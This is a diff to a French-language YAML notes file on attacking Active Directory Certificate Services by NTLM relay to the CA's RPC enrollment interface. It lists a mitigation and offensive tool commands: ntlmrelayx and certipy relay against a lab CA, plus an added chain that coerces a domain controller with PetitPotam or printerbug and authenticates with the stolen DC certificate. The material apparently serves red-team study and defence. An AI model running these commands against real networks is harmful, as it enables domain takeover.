@@ -36,5 +36,5 @@ sections:
       - "**Parade** : imposer la signature RPC d'inscription sur la CA."
   - titre: Outils
     points:
-      - "`ntlmrelayx.py -t rpc://ca.domaine.lab -rpc-mode ICPR -icpr-ca-name REDFISH-CA`"
+      - "`ntlmrelayx.py -t rpc://ca01.domaine.lab -rpc-mode ICPR -icpr-ca-name REDFISH-CA -smb2support` (Impacket ≥ 0.12) puis coercition du compte machine d'un DC (PetitPotam, `printerbug.py`) : le relais demande un certificat de DC → `certipy auth -pfx dc01.pfx -dc-ip 10.0.0.10`."
       - "`certipy relay -target rpc://ca.domaine.lab`"
